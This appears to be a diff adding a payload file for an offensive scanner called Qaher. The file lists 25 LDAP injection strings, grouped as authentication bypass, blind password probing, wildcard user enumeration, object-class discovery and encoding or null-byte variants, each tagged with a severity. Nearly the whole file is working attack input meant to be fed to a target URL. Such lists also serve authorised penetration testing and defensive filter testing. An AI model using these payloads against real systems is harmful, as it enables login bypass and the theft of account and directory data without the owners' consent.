@@ -1,0 +1,43 @@
+# ======================================================
+# LDAP Injection Payloads - Lightweight Directory Access Protocol
+# Description: Auth bypass, blind LDAP, wildcard injection, attribute discovery
+# Count: 25 payloads
+# Usage: qaher -target URL -payload payloads/ldap.txt -type ldap
+# Author: Qaher (قاهر) - Al-Wahsh-Lab | Palestine
+# ======================================================
+# Format: payload|type|subtype|severity
+
+# ========== Auth Bypass (5) ==========
+*|auth_bypass|wildcard|critical
+*)(&|auth_bypass|wildcard_and|critical
+*)(uid=*))(|uid=*|auth_bypass|nested_wildcard|critical
+admin*)(userPassword=*|auth_bypass|admin_wildcard|critical
+*))(|uid=*|auth_bypass|alt_parenthesis|critical
+
+# ========== Blind LDAP (5) ==========
+(userPassword=*)|blind|password_exists|high
+(userPassword=*)(&)|blind|password_and|high
+(|(userPassword=*))|blind|password_or|high
+(&(uid=admin)(userPassword=*))|blind|admin_password|critical
+(userPassword=a*)|blind|password_a|high
+
+# ========== Wildcard Injection (5) ==========
+(uid=*)|wildcard|all_users|high
+(uid=*)(cn=*)|wildcard|all_attributes|high
+(|(uid=admin)(uid=root))|wildcard|multi_user|critical
+(&(uid=*)(objectClass=*))|wildcard|all_objects|high
+(cn=*admin*)|wildcard|admin_search|high
+
+# ========== Attribute Discovery (5) ==========
+(|(objectClass=*))|attr_discovery|all_classes|high
+(|(objectClass=user)(objectClass=person))|attr_discovery|user_person|high
+(|(objectClass=group)(objectClass=organizationalUnit))|attr_discovery|group_ou|high
+(|(objectClass=posixAccount)(objectClass=shadowAccount))|attr_discovery|posix|high
+(objectClass=*)|attr_discovery|class_star|high
+
+# ========== Additional (5) ==========
+(&(uid=admin)(userPassword=%29%28%uid=*))|encoding|url_encode_bypass|high
+(&(uid=%00)(userPassword=*))|null_byte|null_termination|high
+uid=admin,cn=.*,ou=users|regex|cn_regex|high
+(&(uid=admin)(|(userPassword=test1)(userPassword=test2)))|brute|password_multi|high
+(uid=admin)(&)|extraction|admin_extract|critical
